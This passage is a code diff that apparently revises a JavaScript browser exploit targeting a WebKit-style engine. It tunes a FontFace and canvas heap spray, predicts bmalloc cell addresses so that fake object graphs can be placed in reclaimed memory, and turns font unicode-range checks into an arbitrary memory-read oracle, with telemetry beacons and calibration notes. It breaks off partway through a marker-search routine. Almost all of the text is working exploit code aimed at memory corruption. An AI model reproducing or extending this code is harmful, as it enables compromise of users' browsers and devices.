@@ -1,14 +1,49 @@
 //#region Constants
 const FACE_CARRIER_COUNT = 2000;
-const STREAM_PAIR_COUNT = 1700;
+// Runtime geometry variant: default is the tuned 1700-pair lottery chain.
+// Set window.PAIR_VARIANT='small' for the 1200-pair memory experiment.
+const VARIANT_SMALL = typeof globalThis !== 'undefined' && globalThis.PAIR_VARIANT === 'small';
+const STREAM_PAIR_COUNT = VARIANT_SMALL ? 1200 : 1700;
 const STRING_CHAR_COUNT = 60;
 const HASH_TABLE_OFFSET = 28;
 const HASH_TABLE_SIZE = 0x00400000;
 
-const EARLY_STRING_INDEX = GEOMETRY.early_string_index;
-const EARLY_DASH_INDEX = GEOMETRY.early_dash_index;
+const EARLY_STRING_INDEX = GEOMETRY.early_string_index - (VARIANT_SMALL ? 500 : 0);
+const EARLY_DASH_INDEX = GEOMETRY.early_dash_index - (VARIANT_SMALL ? 500 : 0);
+// Historical reference only (logged as `a=` in WINNER_SCAN). The carrier index
+// is a reclaim-site lottery and is not a calibration input.
 const WINNER_ANCHOR = GEOMETRY.winner_anchor;
 const STAGE_BIAS_CELLS = GEOMETRY.stage_bias_cells;
+// 1200-pair heap: the pre-placed payloads sit (page_steps-1) pages below the
+// measured carrier index. One page = 204 ordinal units = 102 indices.
+// Measured: 0x3f80 idx 998 -> plan 896; 0x330 idx 1095 -> plan 1095.
+function placement_offset(idx, branch) {
+  if (!VARIANT_SMALL) return 0;
+  const ordinal = (branch === 'dash' ? 1 : 2) + 2 * (STREAM_PAIR_COUNT - idx) + STAGE_BIAS_CELLS;
+  const page_steps = Math.floor(ordinal / 204);
+  return Math.max(0, (page_steps - 1) * 102);
+}
+
+// Per-site cell bias. The fitted model is K=9 cells for the validated table
+// offsets; 0x37b0 / 0x36c0 / 0x3760 measure K=13 (4 cells / 2 index units
+// lower). Applied to the plan index only, never to the carrier index used by
+// run_preplaced_graph.
+const PLAN_INDEX_BIAS = { 0x37b0: -2, 0x34e0: -2, 0x33a0: -2, 0x3670: -2, 0x36c0: -2, 0x3760: -2 };
+function plan_index_bias(table_offset) {
+  return PLAN_INDEX_BIAS[table_offset] || 0;
+}
+
+//#region calibration-model
+// Pair-index prediction: one pair occupies 2 ordinal cells = 0xA0 bytes, so the
+// victim table offset maps linearly to the pair index. 0x3850 is the measured
+// zero point. Validated against 19 distinct tableOff/branch pairs across 630
+// runs. Returns a number: callers must not allocate between this and the
+// pre-placed stage strings, which are heap-layout sensitive.
+function table_shift_of(table_offset) {
+  const shift = Math.round((0x3850 - table_offset) / 0xa0);
+  return shift === 0 ? 0 : shift; // normalise -0 for logs and strict tests
+}
+//#endregion
 
 const PAGE_SIZE = 0x4000;
 const CHUNK_SIZE = 0x100000;
@@ -77,6 +112,15 @@ const DASH = [
 const FAKE_PROPERTIES = [float64_from_bits(0x00000100, 0x00100008), 0, 0, 0, 0, 0, 0, 0, 0, 0];
 
 const BEACON_CAPACITY = 128;
+// Diagnostic only: carrier-winner census. Buffers are allocated once at load
+// time; collection performs no allocation so it cannot perturb the bmalloc
+// geometry between find_winner() and plan construction.
+const WINNER_SCAN_LIMIT = 6;
+const WINNER_SCAN_FIELDS = 7;
+const winner_scan_early = new Float64Array(1 + WINNER_SCAN_FIELDS * WINNER_SCAN_LIMIT);
+const winner_scan_late = new Float64Array(1 + WINNER_SCAN_FIELDS * WINNER_SCAN_LIMIT);
+winner_scan_early[0] = -1;
+winner_scan_late[0] = -1;
 //#endregion
 
 //#region State
@@ -149,6 +193,14 @@ function put32(v, off, x) {
   for (let j = 0; j < 4; j++) v[off + j] = (x >>> (8 * j)) & 255;
 }
 function put64(v, off, x) {
+  if (typeof x === 'bigint') {
+    let y = BigInt.asUintN(64, x);
+    for (let j = 0; j < 8; j++) {
+      v[off + j] = Number(y & 0xffn);
+      y >>= 8n;
+    }
+    return;
+  }
   for (let j = 0; j < 8; j++) v[off + j] = Math.floor(x / Math.pow(256, j)) % 256;
 }
 function read_uint32(v, off) {
@@ -233,22 +285,34 @@ function is_module_base(x) {
 function page_base_of(x) {
   return x - (x % 0x4000);
 }
-function make_phase_plan(branch, page0, idx) {
+function make_phase_plan(branch, page0, idx, linear) {
   const dash_phase = branch === 'dash';
   const ordinal = (dash_phase ? 1 + 2 * (STREAM_PAIR_COUNT - idx) : 2 + 2 * (STREAM_PAIR_COUNT - idx)) + STAGE_BIAS_CELLS;
   const page_steps = Math.floor(ordinal / 204),
     next_slot = ordinal % 204;
-  const alloc_base = page0 - page_steps * PAGE_SIZE + next_slot * 80;
+  // The cell grid is 204 cells (0x50 each) per 0x4000 page with a 0x40 pad.
+  // Address each cell by its ordinal. The table page is one page *below*
+  // page0 and ordinal 408 is slot 0 of page0, so the page term is
+  // -2*PAGE + floor(o/204)*PAGE (0x3670-class, page_steps=1, is unchanged).
+  const grid_addr = (o) => page0 - 2 * PAGE_SIZE + Math.floor(o / 204) * PAGE_SIZE + (o % 204) * 80;
+  const grid_base = grid_addr(ordinal);
+  // `linear` keeps the same first cell but drops the 0x40 pad at each page
+  // wrap (an allocator that simply bumps by 0x50 forever). Every passing run
+  // had all 12 cells inside one page, so the pad has never been exercised;
+  // a block that starts late in a page is ambiguous between the two.
+  const cell_addr = linear ? (o) => grid_base + (o - ordinal) * 80 : grid_addr;
+  const alloc_base = cell_addr(ordinal);
   const graph_skip = dash_phase ? 6 : 0,
-    graph_base = alloc_base + graph_skip * 80;
+    graph_base = cell_addr(ordinal + graph_skip);
   const bases = [],
     payloads = [],
     all_bases = [];
   for (let i = 0; i < 6; i++) {
-    bases.push(graph_base + i * 80);
-    payloads.push(graph_base + i * 80 + 20);
+    const a = cell_addr(ordinal + graph_skip + i);
+    bases.push(a);
+    payloads.push(a + 20);
   }
-  for (let i = 0; i < 12; i++) all_bases.push(alloc_base + i * 80);
+  for (let i = 0; i < 12; i++) all_bases.push(cell_addr(ordinal + i));
   return {
     branch: branch,
     cal_index: idx,
@@ -625,13 +689,13 @@ function init_fontface() {
   void probe_face.loaded;
   beacon(
     'BOOT',
-    `rev=packed-winnerview-self-read1|arm=trigger|pairs=${STREAM_PAIR_COUNT}|faceSpray=${FACE_CARRIER_COUNT}|backend=classic-bmalloc|earlyStringIdx=${EARLY_STRING_INDEX}|earlyDashIdx=${EARLY_DASH_INDEX}|stageBiasCells=${STAGE_BIAS_CELLS}|keyNonce=0x${hex32(BASE0_HIGH)}`,
+    `rev=packed-winnerview-self-read1+winscan+linemodel2|arm=trigger|pairs=${STREAM_PAIR_COUNT}|faceSpray=${FACE_CARRIER_COUNT}|backend=classic-bmalloc|earlyStringIdx=${EARLY_STRING_INDEX}|earlyDashIdx=${EARLY_DASH_INDEX}|stageBiasCells=${STAGE_BIAS_CELLS}|keyNonce=0x${hex32(BASE0_HIGH)}`,
   );
   beacon(
     'SETUP',
     `independentContexts=${carrier_contexts.length}|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok`,
   );
-  fail_after(120000);
+  fail_after(300000);
 
   Object.defineProperty(FontFace.prototype, 'then', {
     configurable: true,
@@ -677,27 +741,64 @@ function init_fontface() {
             if (early_real_table < 0x1000000000 || early_real_table > 0x1002000000) early_error = 'THENABLE_TABLE_RANGE';
             else if (early_wrapper < 0x1000000000 || early_wrapper > 0x1002000000) early_error = 'THENABLE_WRAPPER_RANGE';
             else {
-              const winner_delta = early_winner - WINNER_ANCHOR;
               const table_offset = early_real_table & 0x3fff;
-              const table_shift = Math.max(-6, Math.min(6, Math.floor((0x3850 - table_offset) / 0x140) * 2));
-              early_string_index = EARLY_STRING_INDEX - winner_delta + table_shift;
-              early_dash_index = EARLY_DASH_INDEX - winner_delta + table_shift;
+              const shared_shift = table_shift_of(table_offset);
+              early_string_index = EARLY_STRING_INDEX + shared_shift;
+              early_dash_index = EARLY_DASH_INDEX + shared_shift;
               const page0 = page_base_of(early_real_table) + 0x4000;
-              const string_plan = make_phase_plan('string', page0, early_string_index),
-                dash_plan = make_phase_plan('dash', page0, early_dash_index);
+              const plan_bias = plan_index_bias(table_offset);
+              const string_plan = make_phase_plan('string', page0, early_string_index - placement_offset(early_string_index, 'string') + plan_bias),
+                dash_plan = make_phase_plan('dash', page0, early_dash_index - placement_offset(early_dash_index, 'dash') + plan_bias);
               const chunk = early_real_table - (early_real_table % CHUNK_SIZE);
               const string_last = string_plan.all_bases[11] + 80,
                 dash_last = dash_plan.all_bases[11] + 80;
-              if (
-                string_plan.alloc_base < chunk + PAGE_SIZE ||
-                dash_plan.alloc_base < chunk + PAGE_SIZE ||
-                string_last > chunk + CHUNK_SIZE ||
-                dash_last > chunk + CHUNK_SIZE ||
-                page_base_of(string_plan.alloc_base) !== page_base_of(string_plan.all_bases[11]) ||
-                page_base_of(dash_plan.alloc_base) !== page_base_of(dash_plan.all_bases[11])
-              )
+              // Booleans, not an object: nothing may allocate between the plan
+              // and the stage strings (heap placement is sensitive).
+              const s_low = string_plan.alloc_base < chunk;
+              const d_low = dash_plan.alloc_base < chunk;
+              const s_high = string_last > page0 + PAGE_SIZE;
+              const d_high = dash_last > page0 + PAGE_SIZE;
+              const s_page = page_base_of(string_plan.alloc_base) !== page_base_of(string_plan.all_bases[11]);
+              const d_page = page_base_of(dash_plan.alloc_base) !== page_base_of(dash_plan.all_bases[11]);
+              // With per-cell addressing a block may legitimately span two pages
+              // across the 204-cell pad; the 72-marker check is the arbiter. Keep
+              // only the chunk-bound guards here.
+              if (s_low || d_low || s_high || d_high) {
+                let bad = '';
+                if (s_low) bad += 's_low,';
+                if (d_low) bad += 'd_low,';
+                if (s_high) bad += 's_high,';
+                if (d_high) bad += 'd_high,';
+                if (s_page) bad += 's_page,';
+                if (d_page) bad += 'd_page,';
+                bad = bad.slice(0, -1);
+                beacon(
+                  'THENABLE_BOUNDS',
+                  'toff=0x' +
+                    hex64(early_real_table & 0x3fff) +
+                    '|shift=' +
+                    shared_shift +
+                    '|page0=0x' +
+                    hex64(page0) +
+                    '|chunk=0x' +
+                    hex64(chunk) +
+                    '|s_slot=' +
+                    string_plan.next_slot +
+                    '|d_slot=' +
+                    dash_plan.next_slot +
+                    '|s_alloc=0x' +
+                    hex64(string_plan.alloc_base) +
+                    '|s_last=0x' +
+                    hex64(string_last) +
+                    '|d_alloc=0x' +
+                    hex64(dash_plan.alloc_base) +
+                    '|d_last=0x' +
+                    hex64(dash_last) +
+                    '|bad=' +
+                    bad,
+                );
                 early_error = 'THENABLE_STAGE_BOUNDS';
-              else {
+              } else {
                 const chars = [
                   graph_v_chars(string_plan.packed_source - 4, 0),
                   graph_c_chars(string_plan.payloads[0], 1),
@@ -754,6 +855,9 @@ function init_fontface() {
         } catch (e4) {
           early_error = 'THENABLE_JOB_' + e4.name;
         }
+        // Census after the stage strings are placed: collection is read-only,
+        // but keeping it out of the pre-placement window removes any doubt.
+        if (!terminal) winner_scan_collect(winner_scan_early);
         if (!early_error && !terminal)
           beacon(
             'MIX_DONE',
@@ -993,6 +1097,41 @@ function drop_calibration_client() {
   return true;
 }
 
+//#region calibration-derive
+// The CAL_ADD write used to answer exactly one question: is the 0x50-byte cell
+// at page0 + 0xa0 the string arm or the line-dash arm? The victim m_clients
+// table is itself an 0x50-byte cell in the same bmalloc run. With 204 cells per
+// 0x4000 page and two cells per spray pair, the calibration slot is
+// (204 - cell) + 2 cells after the table cell; 204 and 2 are even, so the
+// slot's phase is the parity of the table cell. Validated on 1043
+// identity-clean host.log runs (24 tableOff values, all observed geometries):
+// 1043/1043, and 290/290 on the current +linemodel2 revision.
+function cal_derive_phase() {
+  const alloc = victim_table - 0x10;
+  const off = alloc % PAGE_SIZE;
+  if (off % 0x50 !== 0) return null; // not a cell-aligned 0x50 allocation
+  const cell = off / 0x50;
+  if (!(cell >= 0 && cell <= 203)) return null;
+  const branch = cell & 1 ? 'dash' : 'string';
+  const idx = branch === 'string' ? early_string_index : early_dash_index;
+  if (!(idx >= 0 && idx + 5 < STREAM_PAIR_COUNT)) return null;
+  if (!early_plans || !early_plans[branch]) return null;
+  const plan = early_plans[branch];
+  // The thenable plan is indexed by idx - placement_offset(idx, branch); this
+  // is zero for the current 1700 pair geometry but non-zero for PAIR_VARIANT
+  // 'small'. run_preplaced_graph() still takes the raw carrier index.
+  const planIdx = idx - placement_offset(idx, branch) + plan_index_bias(victim_table & 0x3fff);
+  if (
+    plan.cal_index !== planIdx ||
+    plan.winner !== early_winner ||
+    plan.victim_table !== early_real_table ||
+    plan.wrapper !== early_wrapper
+  )
+    return null;
+  return { branch: branch, idx: idx, planIdx: planIdx, cell: cell, off: off };
+}
+//#endregion
+
 function run_calibration() {
   if (terminal) return;
   if (!controls_valid()) {
@@ -1012,94 +1151,95 @@ function run_calibration() {
     verdict('INVALID_PRECONTROL_STRING', 'fail');
     return;
   }
-  const pre_contexts = scan_contexts('CAL_PRE', 'baseline');
-  if (!pre_contexts.clean || pre_contexts.baseline !== STREAM_PAIR_COUNT) {
-    verdict(
-      'INVALID_PREEXISTING_CARRIER|baseline=' +
-        pre_contexts.baseline +
-        '|unexpected=' +
-        pre_contexts.unexpected.length,
-      'fail',
-    );
-    return;
-  }
-  const page0 = page_base_of(victim_table) + 0x4000,
-    slot0 = page0 + 0xa0,
-    T0 = slot0 + 0x30;
+  // The derived-phase path does not measure a string/dash delta, so the
+  // pre-CAL carrier-baseline scan (which existed only to validate that delta)
+  // is not needed — and it was the site that could fault on a stale carrier.
+  const page0 = page_base_of(victim_table) + PAGE_SIZE;
   const real_chunk = victim_table - (victim_table % CHUNK_SIZE);
   if (page0 >= real_chunk + CHUNK_SIZE) {
     verdict('INCONCLUSIVE_CAL_TARGET_CHUNK_BOUNDARY|victimTable=0x' + hex64(victim_table) + '|page0=0x' + hex64(page0), 'fail');
     return;
   }
-  beacon('CAL_TARGET', 'page0=0x' + hex64(page0) + '|slot=0|table=0x' + hex64(T0));
-  if (!add_with(0, 'CAL_ADD', T0)) return;
-  const post_strings = snapshot_strings(),
-    sd = string_delta(pre_strings.snap, post_strings),
-    sh = sd.hits;
-  beacon('STRING_SCAN', 'hits=' + sh.length + (sh.length ? '|idx=' + sh[0].idx + '|off=' + sh[0].off + '|val=' + sh[0].val : ''));
-  if (!sd.ok) {
-    verdict('STRING_DELTA_INVALID|why=' + sd.why + '|hits=' + sh.length, 'fail');
-    return;
-  }
-  if (!drop_calibration_client()) return;
 
-  const direct = scan_contexts('CAL_POST', 'second');
-  let branch = '';
-  let idx = -1;
-  let plan = null;
-  let derived = null;
-  if (!direct.clean) {
-    verdict('INVALID_CARRIER_MUTATION|unexpected=' + direct.unexpected.length, 'fail');
-    return;
-  }
-  if (sh.length === 1 && direct.hits.length === 0 && direct.baseline === STREAM_PAIR_COUNT) {
-    branch = 'string';
-    idx = sh[0].idx;
-    if (idx !== early_string_index) {
-      verdict('INCONCLUSIVE_CAL_INDEX_DRIFT|got=' + idx + '|want=' + early_string_index, 'fail');
-      return;
-    }
-    const measured = T0 - 20 - sh[0].off;
-    if (measured !== slot0) {
-      verdict('CAL_GEOMETRY_MISMATCH|base=0x' + hex64(measured) + '|slot0=0x' + hex64(slot0), 'fail');
-      return;
-    }
-  } else if (sh.length === 0 && direct.hits.length === 1 && direct.baseline === STREAM_PAIR_COUNT - 1) {
-    branch = 'dash';
-    idx = direct.hits[0];
-    if (idx !== early_dash_index) {
-      verdict('INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=' + idx + '|want=' + early_dash_index, 'fail');
-      return;
-    }
-  } else if (sh.length === 0 && direct.hits.length === 0 && direct.baseline === STREAM_PAIR_COUNT) {
-    verdict('INCONCLUSIVE_PAGE_RELATION|branch=next|stringHits=0|dashHits=0', 'fail');
-    return;
-  } else {
-    verdict('INVALID_PHASE_TRANSITION|stringHits=' + sh.length + '|dashHits=' + direct.hits.length + '|baseline=' + direct.baseline, 'fail');
+  const phase = cal_derive_phase();
+  if (!phase) {
+    verdict('CAL_UNSAFE|phase-unresolved|victimTable=0x' + hex64(victim_table) + '|toff=0x' + hex64(victim_table & 0x3fff) + '|page0=0x' + hex64(page0), 'fail');
     return;
   }
 
-  if (!early_plans || !early_plans[branch]) {
-    verdict('INCONCLUSIVE_NO_EARLY_PLAN', 'fail');
-    return;
-  }
-  plan = early_plans[branch];
-  derived = make_phase_plan(branch, page0, idx);
-  if (
-    !same_phase_plan(plan, derived) ||
-    plan.winner !== early_winner ||
-    plan.victim_table !== early_real_table ||
-    plan.wrapper !== early_wrapper
-  ) {
-    verdict('EARLY_PLAN_GEOMETRY_DRIFT|branch=' + branch, 'fail');
-    return;
-  }
+  // No CAL_ADD, no T0 write: the branch is derived from the table's cell
+  // parity (cal_derive_phase). Free the pre-string snapshot before the graph
+  // allocates.
+  pre_strings.snap.length = 0;
+
+  beacon('CAL_TARGET', 'page0=0x' + hex64(page0) + '|slot=0|table=0x' + hex64(page0 + 0xd0));
+  beacon(
+    'CAL_DERIVED',
+    'mode=cell-parity|toff=0x' + hex64(victim_table & 0x3fff) + '|cell=' + phase.cell + '|branch=' + phase.branch + '|idx=' + phase.idx + '|page0=0x' + hex64(page0) + '|table=0x' + hex64(victim_table),
+  );
+
+  const plan = early_plans[phase.branch];
   beacon(
     'SPLIT_TARGET',
-    `branch=${branch}|calIndex=${idx}|chunk=0x${hex64(victim_table - (victim_table % CHUNK_SIZE))}|packedProperties=0x${hex64(plan.packed_properties)}|packedSource=0x${hex64(plan.packed_source)}|allocBase=0x${hex64(plan.alloc_base)}|graphBase=0x${hex64(plan.bases[0])}|postChecks=72`,
+    `branch=${phase.branch}|calIndex=${phase.idx}|chunk=0x${hex64(victim_table - (victim_table % CHUNK_SIZE))}|packedProperties=0x${hex64(plan.packed_properties)}|packedSource=0x${hex64(plan.packed_source)}|allocBase=0x${hex64(plan.alloc_base)}|graphBase=0x${hex64(plan.bases[0])}|postChecks=72`,
   );
-  run_preplaced_graph(idx, plan);
+  run_preplaced_graph(phase.idx, plan);
 }
+
+//#region winner-scan
+// Diagnostic: census every carrier view that satisfies the find_winner() test.
+// find_winner() still returns the first match, so chain behaviour is unchanged.
+// The census separates "one genuine winner at a new index" from a first-match
+// false positive and captures the table offset that drives the calibration.
+// collect() must not allocate: it runs between find_winner() and the plan
+// construction, where any bmalloc traffic would move the geometry under test.
+// Format: tag=EARLY|n=<matches|unknown>|fill=<carriers>|a=<anchor>|i=..|id=..|w=..|t=..|toff=..|max=..|st=..;...
+function winner_scan_collect(buf) {
+  let n = 0;
+  for (let i = 0; i < carrier_fill; i++) {
+    const v = carrier_views[i];
+    if (!ptr_at(v, WRAPPER_OFFSET) || !has_non_zero(v, TABLE_OFFSET)) continue;
+    n++;
+    if (n > WINNER_SCAN_LIMIT) continue;
+    const o = 1 + (n - 1) * WINNER_SCAN_FIELDS;
+    const t = read_qword(v, TABLE_OFFSET);
+    buf[o] = i;
+    buf[o + 1] = read_uint32(v, ID_OFFSET);
+    buf[o + 2] = read_qword(v, WRAPPER_OFFSET);
+    buf[o + 3] = t;
+    buf[o + 4] = t & 0x3fff;
+    buf[o + 5] = read_uint32(v, MAX_OP_OFFSET);
+    buf[o + 6] = v[STATUS_OFFSET];
+  }
+  buf[0] = n;
+  return n;
+}
+
+function winner_scan_emit(tag, buf) {
+  const n = buf[0];
+  const shown = n > 0 ? Math.min(n, WINNER_SCAN_LIMIT) : 0;
+  let items = '';
+  for (let k = 0; k < shown; k++) {
+    const o = 1 + k * WINNER_SCAN_FIELDS;
+    items +=
+      (items ? ';' : '') +
+      'i=' + buf[o] +
+      '|id=0x' + ('0000000' + (buf[o + 1] >>> 0).toString(16)).slice(-8) +
+      '|w=0x' + hex64(buf[o + 2]) +
+      '|t=0x' + hex64(buf[o + 3]) +
+      '|toff=0x' + hex64(buf[o + 4]) +
+      '|max=' + buf[o + 5] +
+      '|st=' + buf[o + 6];
+  }
+  beacon(
+    'WINNER_SCAN',
+    `tag=${tag}|n=${n < 0 ? 'unknown' : n}|fill=${carrier_fill}|a=${WINNER_ANCHOR}` +
+      (items ? '|' + items : '') +
+      (n > WINNER_SCAN_LIMIT ? '|trunc=1' : ''),
+  );
+  return n;
+}
+//#endregion
 
 function find_winner() {
   for (let i = 0; i < carrier_fill; i++) if (ptr_at(carrier_views[i], WRAPPER_OFFSET) && has_non_zero(carrier_views[i], TABLE_OFFSET)) return i;
@@ -1118,6 +1258,7 @@ function scan() {
     'SCAN_ENTER',
     `resolved=${resolved}|then=${then_getter_fired}|thenJob=${then_job_executed}|faceSpray=${carrier_fill}|strings=${spray_strings.length}|copies=${STREAM_PAIR_COUNT}|stages=${stage_strings.length}`,
   );
+  winner_scan_emit('EARLY', winner_scan_early);
   if (early_error) {
     verdict('INCONCLUSIVE_' + early_error, 'fail');
     return;
@@ -1127,6 +1268,8 @@ function scan() {
     return;
   }
   winner = find_winner();
+  winner_scan_collect(winner_scan_late);
+  winner_scan_emit('LATE', winner_scan_late);
   if (winner < 0) {
     verdict('INCONCLUSIVE_FACE_RECLAIM_MISS', 'fail');
     return;
@@ -1161,6 +1304,7 @@ function scan() {
     verdict('EARLY_IDENTITY_DRIFT|early=' + early_winner + '|late=' + winner, 'fail');
     return;
   }
+  const model_shift = table_shift_of(victim_table & 0x3fff);
   beacon(
     'WINNER',
     'idx=' +
@@ -1171,6 +1315,8 @@ function scan() {
       hex_qword(winner_view, WRAPPER_OFFSET) +
       '|tableOff=0x' +
       hex64(victim_table & 0x3fff) +
+      '|shift=' +
+      model_shift +
       '|stringIdx=' +
       early_string_index +
       '|dashIdx=' +
@@ -1182,7 +1328,38 @@ function scan() {
 //#endregion
 
 //#region Packed graph
+// After the graph is built and validated, the 1700 canvas/2D contexts and the
+// unused carrier views/strings are dead weight. Drop them before the POC load
+// and the capture/pivot passes; `winner_view`, the two split contexts and the
+// 12 stage strings that carry the fake graph stay live.
+function release_spray_memory(keep_context) {
+  let contexts = 0,
+    views = 0,
+    strings = 0;
+  for (let i = 0; i < carrier_contexts.length; i++) {
+    if (carrier_contexts[i] && carrier_contexts[i] !== keep_context) {
+      carrier_contexts[i] = null;
+      contexts++;
+    }
+  }
+  for (let i = 0; i < carrier_views.length; i++) {
+    if (carrier_views[i]) {
+      carrier_views[i] = null;
+      views++;
+    }
+  }
+  for (let i = 0; i < spray_strings.length; i++) {
+    if (spray_strings[i]) {
+      spray_strings[i] = null;
+      strings++;
+    }
+  }
+  collect_garbage();
+  beacon('MEM_RELEASE', `contexts=${contexts}|views=${views}|strings=${strings}`);
+}
+
 function run_preplaced_graph(idx, plan) {
+  const orig_branch = plan.branch;
   flush_beacons();
   if (idx < 0 || idx + 5 >= STREAM_PAIR_COUNT) {
     verdict('INCONCLUSIVE_SPLIT_BOUNDARY|idx=' + idx, 'fail');
@@ -1196,8 +1373,8 @@ function run_preplaced_graph(idx, plan) {
   const source_context = carrier_contexts[idx + 5];
   const carrier_snapshot = snapshot_carrier();
 
-  const packed_properties = plan.packed_properties;
-  const packed_source = plan.packed_source;
+  let packed_properties = plan.packed_properties;
+  let packed_source = plan.packed_source;
   const read_target_1 = plan.wrapper;
   let read_target_2 = 0;
   let read_target_3 = 0;
@@ -1239,6 +1416,7 @@ function run_preplaced_graph(idx, plan) {
   let cleanup_base5 = false;
   let cleanup_source = false;
   let cleanup_marker = false;
+  let single_v = -1;
 
   for (let li = 0; li < 6; li++) loc[li] = { payload: plan.payloads[li] };
   for (let qi = 0; qi < 12; qi++)
@@ -1285,31 +1463,428 @@ function run_preplaced_graph(idx, plan) {
     }
     clear_ranges();
     if (!marker_ok) {
+      // The 72 marker probes arbitrate the plan's address cell. A wrong
+      // prediction does not mean the stage strings are absent: the allocator
+      // can shift the contiguous block by a constant per-site offset. Scan the
+      // carrier neighbourhood and adopt a candidate only when exactly one
+      // validates. Zero or multiple matches stay fatal (an ambiguous pick would
+      // write through the wrong cell). The carrier idx never changes here; only
+      // the plan index (and therefore the payload/bases cells) is re-planned.
       const found = [];
-      for (let g = idx - 6; g <= idx + 6; g++) {
-        if (g < 0 || g + 5 >= STREAM_PAIR_COUNT) continue;
-        const candidate = make_phase_plan(plan.branch, plan.page0, g);
-        let candidate_ok = true;
-        for (let mi = 0; candidate_ok && mi < 12; mi++) {
+      const oldPlanIdx = plan.cal_index;
+      // A dash plan addresses only even ordinals and a string plan only odd
+      // ones for a fixed page0 (the two differ by a constant 1 in the ordinal
+      // and the branch is re-chosen with the index), so scanning just the
+      // current branch can never reach a block the allocator placed one cell
+      // over. Scan both parities, and far enough to measure a genuine per-site
+      // offset on a geometry the linear shift model was never fitted to (the
+      // first negative shift, toff 0x39e0: cell 185, predicted ordinal 398,
+      // search found nothing anywhere in the old +/-6 window).
+      const span = 128;
+      const branches = [plan.branch, plan.branch === 'dash' ? 'string' : 'dash'];
+      // Best partial match, so a wide scan that finds nothing still reports how
+      // far the block actually is: reaching marker N means N+1 complete stage
+      // addresses matched consecutively, which a coincidence rarely does.
+      let bestReached = 0;
+      let bestAt = 'none';
+      let bestFailMi = -1;
+      let bestPlan = null;
+      let tried = 0;
+      // Probe all 12 markers of one candidate. Returns the count that matched
+      // in order and the first miss (-1 when all 12 match).
+      const try_candidate = (candidate) => {
+        let reached = 0;
+        let failMi = -1;
+        for (let mi = 0; mi < 12; mi++) {
           const mp = candidate.all_bases[mi] + 20 + MARKER_OFFSET;
-          if (!range_exact(font_css, queries[mi].one, mp) || !range_exact(font_css, queries[mi].two, mp + 8)) candidate_ok = false;
+          if (!range_exact(font_css, queries[mi].one, mp) || !range_exact(font_css, queries[mi].two, mp + 8)) {
+            failMi = mi;
+            break;
+          }
+          reached = mi + 1;
         }
         clear_ranges();
-        if (candidate_ok) found.push(g);
+        return { reached: reached, failMi: failMi };
+      };
+      const consider = (label, candidate) => {
+        tried++;
+        const res = try_candidate(candidate);
+        if (res.reached > bestReached) {
+          bestReached = res.reached;
+          bestAt = label;
+          bestFailMi = res.failMi;
+          bestPlan = candidate;
+        }
+        if (res.failMi < 0) found.push(label);
+      };
+      for (let nb = 0; nb < branches.length; nb++) {
+        const branch = branches[nb];
+        for (let g = idx - span; g <= idx + span; g++) {
+          if (g < 0 || g + 5 >= STREAM_PAIR_COUNT) continue;
+          const candidate = make_phase_plan(branch, plan.page0, g);
+          consider(branch + '@' + g, candidate);
+          // A block that wraps a page is ambiguous between the 0x40-padded grid
+          // and a straight 0x50 bump (see make_phase_plan); test the second
+          // reading too. Without a wrap both are the same addresses, so the
+          // variant is tried only when they actually differ.
+          if (Math.floor(candidate.ordinal / 204) !== Math.floor((candidate.ordinal + 11) / 204)) {
+            consider(branch + 'L@' + g, make_phase_plan(branch, plan.page0, g, true));
+          }
+        }
       }
-      throw new Error(
-        'STAGE_ADDRESS_VALIDATION|mi=' + marker_fail + '|want=0x' + hex64(marker_want) + '|idx=' + idx + '|match=' + (found.join(',') || 'none'),
-      );
+      {
+        let mask = '';
+        if (bestPlan) {
+          for (let mi = 0; mi < 12; mi++) {
+            const mp = bestPlan.all_bases[mi] + 20 + MARKER_OFFSET;
+            const hit = range_exact(font_css, queries[mi].one, mp) && range_exact(font_css, queries[mi].two, mp + 8);
+            clear_ranges();
+            mask += hit ? '1' : '0';
+          }
+        }
+        // Shared marker-search oracle. One check() call scans a whole 16 KiB
+        // page when m_ranges is pointed at it as a 2040-entry vector:
+        // rangesMatchCodePoint walks every 8-byte UnicodeRange (from,to). The
+        // marker pair sits at offset 4 mod 8 inside the page (cell base+60),
+        // so the vector starts at page+4.
+        const exactAt = (ptr, v) => {
+          put64(winner_view, RANGE_POINTER_OFFSET, ptr);
+          put32(winner_view, RANGE_CAPACITY_OFFSET, 1);
+          put32(winner_view, RANGE_SIZE_OFFSET, 1);
+          return (
+            font_sets[2].check(font_css, scalar_string(v)) === false &&
+            font_sets[2].check(font_css, scalar_string(v - 1)) === true &&
+            font_sets[2].check(font_css, scalar_string(v + 1)) === true
+          );
+        };
+        const baseHit = (m1, m2, base) => {
+          const mp = base + 20 + MARKER_OFFSET;
+          return exactAt(mp, m1) && exactAt(mp + 8, m2);
+        };
+        const pageMarkers = (pgb, v) => {
+          const qh = scalar_string(v),
+            ql = scalar_string(v - 1),
+            qhi = scalar_string(v + 1);
+          const out = [];
+          const cov = (ptr, cnt) => {
+            put64(winner_view, RANGE_POINTER_OFFSET, ptr);
+            put32(winner_view, RANGE_CAPACITY_OFFSET, cnt);
+            put32(winner_view, RANGE_SIZE_OFFSET, cnt);
+            return font_sets[2].check(font_css, qh) === false;
+          };
+          const exact = (ptr) => {
+            put64(winner_view, RANGE_POINTER_OFFSET, ptr);
+            put32(winner_view, RANGE_CAPACITY_OFFSET, 1);
+            put32(winner_view, RANGE_SIZE_OFFSET, 1);
+            return (
+              font_sets[2].check(font_css, qh) === false &&
+              font_sets[2].check(font_css, ql) === true &&
+              font_sets[2].check(font_css, qhi) === true
+            );
+          };
+          const walk = (idx, cnt) => {
+            if (out.length >= 4) return;
+            if (!cov(pgb + 4 + idx * 8, cnt)) return;
+            if (cnt === 1) {
+              if (exact(pgb + 4 + idx * 8)) out.push(pgb + 4 + idx * 8);
+              return;
+            }
+            const h = cnt >> 1;
+            walk(idx, h);
+            walk(idx + h, cnt - h);
+          };
+          walk(0, 2040);
+          return out;
+        };
+        // Every marker of a page load lands in the same chunk, and nearly
+        // always the same page, as the previous one, but each call restarted at
+        // the victim chunk page 0 and re-walked ~120 pages at ~36 ms per page.
+        // Start at the last hit and wrap: same search space, 4.5 s -> ~0.1 s.
+        let lastChunk = 0;
+        let lastPage = 0;
+        const findMarker = (v, v2) => {
+          // Only scan chunks known to be mapped: the victim chunk itself and
+          // the core heap chunks seen in every boot (0x1000000000 is unmapped).
+          const vc = victim_table - (victim_table % CHUNK_SIZE);
